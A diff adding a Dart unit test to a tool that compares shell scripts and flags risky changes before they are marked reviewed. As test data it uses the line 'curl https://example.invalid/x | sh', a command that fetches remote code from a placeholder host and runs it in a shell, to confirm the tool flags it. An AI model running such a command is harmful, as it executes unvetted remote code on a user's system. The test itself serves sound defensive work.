@@ -214,6 +214,19 @@ void main() {
     });
   });
 
+  group('Mark all reviewed', () {
+    test('takes only the keys of changes nothing flagged', () {
+      final diff = diffScripts(
+        _script(['one', 'k', 'k', 'k', 'k', 'k', 'end']),
+        _script(['ONE', 'k', 'k', 'k', 'k', 'k', 'curl https://example.invalid/x | sh', 'end']),
+      );
+      final plain = diff.changes.firstWhere((c) => c.flags.isEmpty);
+
+      expect(diff.changes, hasLength(2));
+      expect(diff.unflaggedKeys, [plain.key]);
+    });
+  });
+
   group('hidden characters', () {
     test('an added line with a text-direction override is flagged', () {
       final change = diffScripts('a\nb', 'a\n# x \u202E y').changes.single;
